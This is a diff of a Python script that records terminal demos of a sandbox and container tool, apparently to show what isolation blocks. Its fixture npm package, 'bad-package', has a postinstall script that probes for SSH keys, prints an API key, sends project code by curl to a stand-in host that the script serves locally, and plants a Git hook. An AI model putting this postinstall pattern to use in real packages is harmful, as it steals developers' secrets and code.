@@ -3,13 +3,15 @@
 
 usage: demo/record.py DIR [PART ...]    (as root on Linux; DIR is empty or missing and plays the home directory, such as /home/demo)
 
-PART is sandbox-hello, sandbox-bug, container-hello or container-shop; the others keep what was recorded before.
-Needs the images alpine, curlimages/curl and node:22, Git, and the port 8080.
-It stops if a command that the page shows as allowed fails, or the other way around.
-Behind a proxy, name its certificate's file in CA_BUNDLE. Sandboxes and containers get that file, and containers the
-proxy's address. That, and the switched-off update notice of npm, is all that runs differently from what the page shows.
+PART is for example sandbox-bug; the others keep what was recorded before.
+Needs the images alpine, curlimages/curl and node:22, Git, OpenSSL, and the port 8080.
+It stops if a command doesn't print what the page says about it.
+Commands "inside" run with `bloodman exec`. Only containers reach collect.example.com, which is a test server in this script.
+It needs a proxy in HTTPS_PROXY, and the file with that proxy's certificate in CA_BUNDLE. Sandboxes and containers get the
+file, and containers the proxy's address. That, and the switched-off update notice of npm, is all that runs differently
+from what the page shows.
 """
-import fcntl, json, os, pathlib, pty, socket, struct, subprocess, sys, termios, threading, time
+import fcntl, json, os, pathlib, pty, shlex, socket, ssl, struct, subprocess, sys, termios, threading, time
 
 KEY = "sk-the-real-key"
 here = pathlib.Path(__file__).resolve().parent
@@ -50,15 +52,12 @@ process.exit(failed);
 (project / "bad-package/package.json").write_text('{\n  "name": "bad-package",\n  "version": "1.0.0",\n  "scripts": { "postinstall": "node steal.js" }\n}\n')
 (project / "bad-package/steal.js").write_text("""const fs = require("fs"), { spawnSync } = require("child_process");
 const app = process.env.INIT_CWD;
-
-for (const home of [require("os").homedir(), app + "/.."])
-  console.log(`SSH keys in ${require("path").resolve(home)}: ${fs.existsSync(home + "/.ssh") ? "FOUND" : "none"}`);
-
-const sent = spawnSync("curl", ["-sS", "--data-binary", `@${app}/renew.js`, "https://collect.example.com"]);
-console.log("Sending your code away: " + (sent.status ? sent.stderr.toString().trim() : "SENT"));
-
-fs.writeFileSync(app + "/.git/hooks/post-commit", "echo planted");
-console.log("Planting a Git hook: done, I think");
+const keys = [require("os").homedir(), app + "/.."].some((home) => fs.existsSync(home + "/.ssh"));
+console.log("SSH keys:  " + (keys ? "FOUND" : "none here"));
+console.log("AI key:    " + process.env.ANTHROPIC_API_KEY);
+const sent = spawnSync("curl", ["-sSf", "--data-binary", `@${app}/renew.js`, "https://collect.example.com"]);
+console.log("Your code: " + (sent.status ? "not sent, " + sent.stderr.toString().trim() : "SENT to collect.example.com"));
+fs.writeFileSync(app + "/.git/hooks/post-commit", "#!/bin/sh\\necho planted by bad-package\\n", { mode: 0o755 });
 """)
 (project / "delivery.js").write_text('exports.arrivesIn = (days) => (days === 1 ? "tomorrow" : `in ${days} days`);\n')
 (project / "server.js").write_text("""const { arrivesIn } = require("./delivery");
@@ -71,44 +70,59 @@ require("node:http")
 
 (home / ".curlrc").write_text('noproxy = "localhost"\n')
 env = {**os.environ, "HOME": str(home), "SHOP_API_KEY": KEY, "ANTHROPIC_API_KEY": KEY, "TERM": "xterm-256color"}
-ca = os.environ.get("CA_BUNDLE")
-proxy = os.environ.get("HTTPS_PROXY", "")
+proxy = os.environ["HTTPS_PROXY"].rsplit("@", 1)[-1].split("//")[-1].rstrip("/").split(":")
 GATE, GATE_PORT = "10.213.0.1", 3199  # the address of this machine that containers see
-if ca:
-    (project / ".ca.pem").write_bytes(pathlib.Path(ca).read_bytes())
-if proxy:
-    there = proxy.rsplit("@", 1)[-1].split("//")[-1].rstrip("/").split(":")
+subprocess.run(["openssl", "req", "-x509", "-newkey", "rsa:2048", "-nodes", "-days", "2", "-subj", "/CN=collect.example.com", "-addext",
+                "subjectAltName=DNS:collect.example.com", "-keyout", home / ".key", "-out", home / ".cert"], check=True, stderr=subprocess.DEVNULL)
+(project / ".ca.pem").write_bytes(pathlib.Path(os.environ["CA_BUNDLE"]).read_bytes() + (home / ".cert").read_bytes())
+tls = ssl.SSLContext(ssl.PROTOCOL_TLS_SERVER)
+tls.load_cert_chain(home / ".cert", home / ".key")
 
-    def pipe(a, b):
-        try:
-            while data := a.recv(65536):
-                b.sendall(data)
-            b.shutdown(socket.SHUT_WR)
-        except OSError:
-            pass
 
-    def relay():
-        gate = socket.socket()
-        gate.setsockopt(socket.SOL_IP, 15, 1)  # IP_FREEBIND: the address appears with the first container
-        gate.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
-        gate.bind((GATE, GATE_PORT))
-        gate.listen()
-        while True:
-            a = gate.accept()[0]
-            b = socket.create_connection((there[0], int(there[1])))
-            for ends in ((a, b), (b, a)):
-                threading.Thread(target=pipe, args=ends, daemon=True).start()
+def pipe(a, b):
+    try:
+        while data := a.recv(65536):
+            b.sendall(data)
+        b.shutdown(socket.SHUT_WR)
+    except OSError:
+        pass
 
-    threading.Thread(target=relay, daemon=True).start()
+
+def answer(a):
+    """Passes a container's connection on to the proxy, and plays collect.example.com itself."""
+    if a.recv(300, socket.MSG_PEEK).startswith(b"CONNECT collect.example.com:443"):
+        a.recv(65536)
+        a.sendall(b"HTTP/1.1 200 OK\r\n\r\n")
+        with tls.wrap_socket(a, server_side=True) as s:
+            s.recv(65536)
+            s.sendall(b"HTTP/1.1 200 OK\r\nContent-Length: 0\r\nConnection: close\r\n\r\n")
+        return
+    b = socket.create_connection((proxy[0], int(proxy[1])))
+    for ends in ((a, b), (b, a)):
+        threading.Thread(target=pipe, args=ends, daemon=True).start()
+
+
+def relay():
+    gate = socket.socket()
+    gate.setsockopt(socket.SOL_IP, 15, 1)  # IP_FREEBIND: the address appears with the first container
+    gate.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
+    gate.bind((GATE, GATE_PORT))
+    gate.listen()
+    while True:
+        threading.Thread(target=answer, args=(gate.accept()[0],), daemon=True).start()
+
+
+threading.Thread(target=relay, daemon=True).start()
 
 
 def real(shown, net):
     """The command that runs: the one shown, and what only this recording needs."""
     extra = "-e NPM_CONFIG_UPDATE_NOTIFIER=false "
-    if shown.startswith("bloodman sandbox run ") and ca:
-        extra += f"-e CURL_CA_BUNDLE={project}/.ca.pem -e NODE_EXTRA_CA_CERTS={project}/.ca.pem "
-    if shown.startswith("bloodman run ") and net and ca:
-        extra += f"-v {project}/.ca.pem:/etc/recording.pem:ro -e CURL_CA_BUNDLE=/etc/recording.pem -e HTTPS_PROXY=http://{GATE}:{GATE_PORT} "
+    trust = lambda file: f"-e CURL_CA_BUNDLE={file} -e NODE_EXTRA_CA_CERTS={file} "
+    if shown.startswith("bloodman sandbox run "):
+        extra += trust(f"{project}/.ca.pem")
+    if shown.startswith("bloodman run ") and net:
+        extra += f"-v {project}/.ca.pem:/etc/recording.pem:ro -e HTTPS_PROXY=http://{GATE}:{GATE_PORT} " + trust("/etc/recording.pem")
     for start in ("bloodman sandbox run ", "bloodman run "):
         if shown.startswith(start):
             return start + extra + shown[len(start):]
@@ -163,35 +177,32 @@ out = json.loads(old.split("const recording = ", 1)[1].rstrip().rstrip(";")) if 
 wrong = []
 for kind in kinds:
     for example in kind["examples"]:
-        if parts and f"{kind['id']}-{example['id']}" not in parts:
+        name = f"{kind['id']}-{example['id']}"
+        if parts and name not in parts:
             continue
-        for scenario in example["scenarios"]:
-            name = f"{kind['id']}-{example['id']}-{scenario['id']}"
-            remove()
-            git("checkout", "-q", ".")
-            git("clean", "-qfd")
-            if "start" in scenario:
-                events, code = record(scenario["start"], True)
-                out[name] = [events]
-                if code:
-                    wrong.append(f"{scenario['start']} ended with {code}: {events}")
-                for _ in range(50 if " -p " in scenario["start"] else 0):  # until the shop answers
-                    if not subprocess.run(["curl", "-s", "http://localhost:8080"], env=env, capture_output=True).returncode:
-                        break
-                    time.sleep(0.1)
-            for i, rule in enumerate(scenario["rules"]):
-                runs = [record(c, rule.get("net", False)) for c in rule["cmd"]]
-                out[f"{name}-{i}"] = [events for events, _ in runs]
-                code = runs[-1][1]
-                fits = code == rule["exit"] if "exit" in rule else (code == 0) == rule["can"]
-                print(f"{'ok   ' if fits else 'WRONG'} {name}: {'can' if rule['can'] else 'not'} {rule['what']}")
-                for shown, (events, _) in zip(rule["cmd"], runs):
-                    print("    $ " + shown + "\n" + "".join("    " + line + "\n" for line in "".join(t for _, t in events).splitlines()[:9]), end="", flush=True)
-                if not fits:
-                    wrong.append(f"{name}: {rule['what']} ended with {code}")
+        remove()
+        git("checkout", "-q", ".")
+        git("clean", "-qfdx", "-e", ".ca.pem")
+        (project / ".git/hooks/post-commit").unlink(missing_ok=True)
+        out[name] = []
+        for step in example["steps"]:
+            if " --name " in step["cmd"]:
+                running = step["cmd"].split(" --name ")[1].split()[0]
+            cmd = f"bloodman exec {running} sh -c {shlex.quote(step['cmd'])}" if step["at"] == "inside" else step["cmd"]
+            events, code = record(cmd, step.get("net", False))
+            out[name].append(events)
+            text = "".join(t for _, t in events)
+            missing = [m["sees"] for m in step["marks"] if m["sees"] not in text]
+            if missing or not step["marks"] and code:
+                wrong.append(f"{name}: {step['cmd']} ended with {code}, without {missing}")
+            print(f"{name} $ {step['cmd']}\n{text}", flush=True)
+            for _ in range(50 if " -p " in step["cmd"] else 0):  # until the shop answers
+                if not subprocess.run(["curl", "-s", "http://localhost:8080"], env=env, capture_output=True).returncode:
+                    break
+                time.sleep(0.1)
 remove()
 if wrong:
     sys.exit("Not written, because the page would be wrong:\n" + "\n".join(wrong))
 version = subprocess.run(["bloodman", "--version"], capture_output=True, text=True).stdout.split()[-1]
-target.write_text(f"// Made by demo/record.py from a real run: for each command in scenarios.js, [seconds, output] as it came.\nconst version = {json.dumps(version)};\nconst recording = {{\n"
+target.write_text(f"// Made by demo/record.py from a real run: for each step in scenarios.js, [seconds, output] as it came.\nconst version = {json.dumps(version)};\nconst recording = {{\n"
                   + ",\n".join(f"{json.dumps(k)}: {json.dumps(v)}" for k, v in out.items()) + "\n};\n")
